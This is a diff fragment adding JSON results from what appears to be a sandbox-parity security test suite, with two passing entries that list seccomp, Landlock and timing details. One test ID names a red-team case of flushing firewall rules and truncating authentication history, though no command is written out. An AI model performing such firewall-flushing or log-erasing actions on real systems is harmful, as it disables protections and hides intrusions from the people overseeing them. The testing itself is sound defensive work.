+      "surface": "S7_TLDC",
+      "title": "Phase-2 Sandbox Parity on rt_kcc_03_nft_flush_truncate_auth_history",
+      "passed": true,
+      "reasons": [],
+      "detail": "parity=100%, worker_pid=322, seccomp=True, landlock_abi=4, tier=T4",
+      "elapsed_ms": 10.65
+    },
+    {
+      "id": "rt_parity_10_rt_twin_08_node_json_stringify",
+      "surface": "S7_TLDC",
+      "title": "Phase-2 Sandbox Parity on rt_twin_08_node_json_stringify",
+      "passed": true,
+      "reasons": [],
+      "detail": "parity=100%, worker_pid=323, seccomp=True, landlock_abi=4, tier=T0",
+      "elapsed_ms": 170.88
+    }
+  ]
+}
